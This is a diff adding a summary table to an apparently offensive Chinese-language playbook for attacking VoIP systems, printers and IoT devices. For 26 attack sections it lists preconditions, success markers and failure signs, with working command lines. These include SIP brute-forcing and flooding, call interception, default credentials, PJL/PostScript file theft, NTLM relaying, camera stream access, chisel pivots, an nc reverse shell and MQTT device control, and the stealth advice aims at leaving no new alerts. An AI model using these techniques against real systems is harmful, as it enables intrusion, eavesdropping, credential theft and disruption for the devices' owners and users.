@@ -5,6 +5,7 @@
 **上下游**：上游 `credential-lateral/`（凭据重用、SMB 中继），下游 `hardware-firmware/`（固件解包、QEMU、串口），横切 `ot-ics/`（同段交换机的门禁、楼控、电表）。
 
 > 命令按 `10.0.0.0/24` 示例网段书写。`$T` = 目标 IP，`$LHOST` = 攻击机 IP，`$IFACE` = 出网网卡。
+> **判据速查**：26 节的前置 / 成功判据 / 失败特征汇总在文末 [判据速查表（全 26 节）](#判据速查表全-26-节)。
 
 ---
 
@@ -548,3 +549,36 @@ nuclei -l prn_ext.txt -t http/exposures/ -o nuclei_prn.txt
 | DHCP option 66 劫持 | 同段出现第二个 DHCP、话机集体重注册 | `dhcp-host=` 只对目标 MAC 定向下发 |
 | TFTP 拉配置 | 69/udp 的 `RRQ` 读 `*.cfg` / `SEP*.cnf.xml` | 单文件单次、避开话机集中开机时段 |
 | CoAP / UPnP 探测 | 5683 上 `/.well-known/core` GET、IGD 日志新增端口映射 | 默认源端口、单资源单次，用完 `DeletePortMapping` 收回 |
+
+---
+
+## 判据速查表（全 26 节）
+
+| 节 | 前置 | 成功判据 | 失败特征 |
+|---|---|---|---|
+| §1 发现（svmap） | 目标网段可达、UDP/5060 未被过滤、`sipvicious` 就位 | `svmap` 输出 `IP:5060 \| SIP` 行；`svmap --fp` 打出 `User-Agent`/`Server`/`Allow`/`Supported` 指纹 | `Timeout`（包被丢）、`0 results`、`Connection reset`、回 `403 Forbidden` |
+| §2 扩展枚举（svwar） | §1 确认 5060 有 SIP 服务；分机号段已知（默认 100–999） | `svwar` 输出 `Extension 1001 exists`；响应码分档命中 `401/407` | 全 `404`、`403 Forbidden`（换 `-m INVITE` 仍空）、`Timeout`（fail2ban 起效）、速率过高被掐 |
+| §3 密码爆破（svcrack + sipdump/sipcrack） | 存在分机（§2 命中 `401/407`）、口令字典、线上路线限速 `-t 0.5` | `svcrack` 输出 `password found: xxx`；`sipdump` 生成 dump 文件且 `sipcrack` 能解析出 hash 并跑出明文 | 全程 `Wrong password`、fail2ban 后 `Timeout`、dump 文件 0 字节、`sipcrack` 报 `no hashes found` |
+| §4 呼叫劫持 / 监听 / 音频还原 | 抓到一对 401 挑战 + 带 `Authorization` 的 REGISTER，或位于话机同段的镜像口 | `tshark -r voip.pcap -q -z rtp,streams` 列出 SSRC/编码/包数/时长；`sox` 转出的 `s1.wav` 能听清人声；Wireshark `Telephony → RTP → RTP Player` 可播放 | pcap 里无 RTP 包、`rtp,streams` 为空、`sox` 出纯噪声（编码选错）、`Encrypted RTP`（SRTP） |
+| §5 SIP 层攻击（SIPp 泛洪 + REGISTER 劫持 + sipsak） | 自写 `/tmp/flood.xml` 场景、`sipp` 在位；劫持需已知口令或已拿到 nonce 的 `Authorization` | `sipp ... -m 20000 -bg` 打出 `Successful call` 与 `Call Rate`，目标 5060 呼损上升；REGISTER 劫持后 `nc` 收到 `200 OK`、原话机掉线、`sipp -sn uas` 能接到该分机来电 | `401 Unauthorized`、`407 Proxy Authentication Required`、`403 Forbidden`、`500 Server Internal Error`、`503 Service Unavailable`、`Timeout` |
+| §6 Asterisk / FreeSWITCH 服务面（AMI / ESL / mod_xml_rpc） | 5038 / 8021 / 8080 可达；默认口令（`admin/amp111`、`ClueCon`、`freeswitch:works`）或已爆出的口令 | AMI 返回 `Response: Success` + `Message: Authentication accepted`，`Originate` 后分机响铃；ESL `fs_cli -H ... -p ClueCon` 进提示符并 `status` 有回显；`curl -u freeswitch:works .../webapi/status` 返回 `UP` | `Response: Error` / `Message: Authentication failed`、`Access Denied`、`-ERR invalid`、`401 Unauthorized`、`Timeout` |
+| §7 话机硬件：默认口令 + 配置文件凭据 | 话机 web（80/443）可达；厂商默认表已对号 | `curl -s --digest -u admin:admin http://$T/ -o page.html` 返回 200 并拿到配置页；「配置文件导出/备份」得到含 `account.1.password` / `auth_pass` / `reg.1.auth.password` 的明文 XML | `401 Unauthorized`、`403 Forbidden`、302 跳登录页、Digest 认证失败 |
+| §8 从 VoIP 打到内网（TFTP / DHCP option 66 / 话机 SSRF） | 69/udp TFTP 可达或可控 DHCP（`dnsmasq`）；话机 provisioning 指向已知 | `tftp $T -c get 0015650a1b2c.cfg` 拉到非空文件且含 SIP 账号口令；option 66 下发后 `[LHOST]` 的 http 日志出现批量话机请求；话机 `Action URL` 指到自控地址后收到回连 | `Timeout`、`TFTP error: File not found`、`Access violation`、同段已有 DHCP 使 `dnsmasq` 起不来、话机回连为 0 |
+| §9 检测（VoIP） | 能读 `/var/log/asterisk/security`、`full`、`freeswitch.log`、`fail2ban.log` 或镜像流量 | 日志里 `failed to authenticate` / `No matching peer found` / `Wrong password` 成串，UA 出现 `friendly-scanner` / `sundayddr` / `sipvicious`；Suricata sid 4000001 / 4000002 命中 | `security.log` 0 字节（`logger.conf` 未开 `security =>`）、两条 sid 无命中、只有正常 OPTIONS 心跳 |
+| §10 打印机识别（PRET 探测 / 9100 / IPP / SNMP） | 9100/631/515/161 有开放端口；`nmap` 的 `pjl-ready-message` 可用 | 9100 端口：`nc` 连上后发 `@PJL INFO ID` 有 `@PJL` 响应；PJL `INFO ID` 返回打印机型号字符串；`python3 pret.py $T printer` 打出语言与型号；`snmpwalk ... 1.3.6.1.2.1.43.5.1.1.1` 返回 `prtGeneralPrinterName` | 无 `@PJL` 响应、`Connection refused`、`Timeout`、IPP 回 `401 Unauthorized`、SNMP `Timeout: No Response` |
+| §11 PJL / PS 语言注入 | §10 确认 9100 可写且识别出 PJL | PRET `FSUPLOAD`：目标返回文件内容（如 `win.ini` 文本）；`@PJL FSDIRLIST NAME="0:\"` 打出目录项；`FSDOWNLOAD` 写入后 `FSUPLOAD` 读回同字节数 | `@PJL ERROR`、`FILE NOT FOUND`、读到 0 字节、写入后 `SIZE` 不符、只回 `rcvd` 而文件未落地 |
+| §12 PostScript 攻击 | 解释器接受 PS（PRET `ps` 模式可进）、`SAFER` 关闭 | `exec payload.ps` 后 `=` 打出 `/etc/passwd` 或 `win.ini` 内容；`(w) file` 写入的文件能用 `FSUPLOAD` 读回；`{ } loop` 后面板冻结、队列堵死 | `invalidfileaccess`、`VMerror`、`syntaxerror`、`Error: /undefined`、PS 被当纯文本打印出来 |
+| §13 打印任务窃取 | 镜像口或与打印机同段；`tcpdump` 可写盘 | `tcpdump -i $IFACE -A -s0 'tcp port 9100'` 抓到明文 PCL/PS，`strings` 读到合同金额/证件号；Wireshark `File → Export Objects → HTTP` 导出 PDF/JPG 原件 | 抓到全 TLS 密文（IPP over HTTPS）、`jobs.txt` 空、只有 SNMP 心跳、`HTTP/1.1 401` |
+| §14 打印机凭据（LDAP / Scan-to-SMB / PJL 读配置） | web 管理面已进（§7/§10 的默认或弱口令）；`@PJL FSUPLOAD` 读权限 | `curl -s -b cookie.txt http://$T/hp/device/ldapConfig \| grep -iE 'bind\|pass'` 打出绑定 DN 与明文口令；通讯簿导出 CSV 含 `\\fileserver\scan` + `DOMAIN\svc-scan` + 口令；`FSUPLOAD` 拉到 `DeviceConfig.xml` | `401 Unauthorized`、`403 Forbidden`、页面回 `Access Denied`、通讯簿导出 0 字节、`FSUPLOAD` 回 `FILE NOT FOUND` |
+| §15 横向跳板（Responder / ntlmrelayx / SNMP 写） | 打印机加域且内建 SMB 客户端（Scan-to-Folder / 固件 UNC）；`Responder`、`impacket` 在位 | `responder -I $IFACE -wv` 抓到 `NTLMv2-SSP Hash` 且 `hashcat -m 5600` 跑出明文；`ntlmrelayx.py` 打出 `Authenticated to`；`snmpset` 返回 `... = STRING: "pwned"` | `SMB signing required`（中继失败）、`STATUS_LOGON_FAILURE`、`hashcat` 全部 `Exhausted`、`snmpset` 回 `Timeout` |
+| §16 Praeda 批量提取 | 网段内多台 9100/80/443 开放；`perl` 环境与 `Praeda` 就位 | `perl praeda.pl -s 10.0.0.0/24 -p 80,443,9100 -o ./praeda-out` 结束生成按 IP 命名的目录，含型号 / 序列号 / 固件版本 / 页面计数 / 地址簿 | 输出目录为空、大量 `401 Unauthorized`、`perl: module not found`、目标 `Timeout` |
+| §17 检测（打印机） | 9100/631 流量可镜像；设备 syslog 指向 `udp/514` | 抓到 `@PJL FS` / `LOAD` 与 UEL `1b 25 2d 31 32 33 34 35 58`；Suricata sid 4000011 / 4000012 命中；`@PJL USTATUS` 里出现异常 `CODE=` | 只有正常 PCL 打印流、无 UEL、`CODE=` 全为 0、规则未加载（sid 无命中） |
+| §18 IoT 发现（Shodan / FOFA / cameradar / ONVIF） | 测绘 API key（FOFA / Censys / Shodan）或内网可扫；`cameradar`、`socat` 在位 | `nmap -Pn -p 554,8554,37777,1883,5683 ... --open` 出 `open` 行；`cameradar -t 10.0.0.0/24 -p 554` 打出可用 RTSP 路径；WS-Discovery 探针收到 `ProbeMatches` 含 `NetworkVideoTransmitter` | 全 `filtered`、`cameradar` 报 `0 devices found`、3702 无回包（组播被挡）、API 回 `401` |
+| §19 摄像头 / NVR（RTSP / ONVIF / 大华 CGI） | 有口令（默认表或爆破所得）或存在未授权 CGI | RTSP：`ffprobe -rtsp_transport tcp rtsp://...` 返回流信息（`Stream #0:0: Video: h264`）；`ffmpeg ... -t 5 shot.jpg` 出图能看清画面；ONVIF：`onvif-zeep` 的 `GetDeviceInformation` 返回型号；`magicBox.cgi?action=getSystemInfo` 返回 JSON | `RTSP/1.0 401`、`RTSP/1.0 404`、`Connection reset`、`Invalid data found when processing input`、ONVIF `SOAP Fault: Not Authorized` |
+| §20 默认口令表（IoT 常用 20 条） | 登录入口已定位（`rtsp://`、`/cgi-bin/`、`/ISAPI/System/deviceInfo`、`/RPC2`、web 表单） | 表内任一组返回 200 或 `RTSP/1.0 200 OK`，进管理页或拉到流；`/ISAPI/System/deviceInfo` 打出 `deviceName` / `serialNumber` | `401 Unauthorized`、`403 Forbidden`、`RTSP/1.0 401`、连续失败后账号锁定或 `429` |
+| §21 MQTT（1883 / 8883） | `mosquitto_sub` 在位、broker 可达（8883 带 `--cafile`） | MQTT `#` 订阅：`mosquitto_sub -t '#'` 持续收到消息（继电器状态、电表读数、`zigbee2mqtt/bridge/info`）；`$SYS/#` 打出 broker 指标；`/set` 发布后设备状态跳变 | MQTT `Connection Refused: not authorised`、`Connection Refused: identifier rejected`、订阅成功 0 消息、`Socket error: Connection refused` |
+| §22 CoAP / UPnP | 5683/udp 或 1900/udp 可达；`coap-client`、`upnpc`/`miranda` 在位 | `coap-client -m get coap://$T/.well-known/core` 返回资源列表；`upnpc -l` 列出「外网端口 → 内网主机」映射；`AddPortMapping` 后 `upnpc -l` 出现新条目 | `4.04 Not Found`、`4.01 Unauthorized`、`timeout`、`718 ConflictInMappingEntry`、`No IGD found` |
+| §23 固件 | 拿到 `firmware.bin` / `.rfu` / `.fwu` 原件；`binwalk` 在位 | `binwalk -Me fw.bin` 递归解出 `squashfs-root`；`grep -rniE 'password\|BEGIN RSA'` 在 `etc/` 打出明文口令或私钥；`binwalk -A` 打出 CPU 架构 | 解包目录为空、签名校验失败后设备拒刷、只识别到 `gzip` 无文件系统、固件为全加密 blob |
+| §24 IoT 打到内网（NVR 凭据 / chisel / 双网卡） | 已有设备侧命令执行或未授权 CGI（§19）；`chisel` 可落地 | `configManager.cgi?action=getConfig&name=All` 拉出全通道 `Password` / `FTP` / `DDNS` / `SMTP` 行；`chisel client ... R:socks` 打出 `socks5 listening` 且 `proxychains` 通内网；`nc -e /bin/sh` 拿到反弹 shell | `401 Unauthorized`、`configManager` 返回空 `table`、`chisel` 连不上（`Connection refused`）、busybox 精简无 `nc -e` |
+| §25 外网暴露面测绘 | FOFA / Censys API key；`nuclei` 模板已更新 | `nuclei -t http/cves/ -severity critical,high` 出 `[cve-2021-36260] ... [high]` 命中行；端口组合命中 `554+8000+37777`（国产 NVR）/ `9100+631+515`（复合机）/ `5060+5061+8088`（IPPBX 带 web 面） | 结果 0 条、API 回 `401` / `403`、目标全 `filtered`、WAF 挑战页挡住（`403 Forbidden`） |
+| §26 最弱一环优先级 | 前面各节的探测结果已汇总，每个面至少一次只读验证 | 按「只读 > 只写一个字节 > 触发呼叫 > 重启设备 > 爆破」推进，P0 两项（MQTT `#` 订阅、9100 `FSUPLOAD`）至少一项出实料（设备状态或宿主卷文件）；单次动作后设备日志无新增告警 | 只读档全空（MQTT 无消息 + `FSUPLOAD` 无回包）、一动设备就重启（噪声超预算）、读档被 `401` / `403` 连环挡住 |
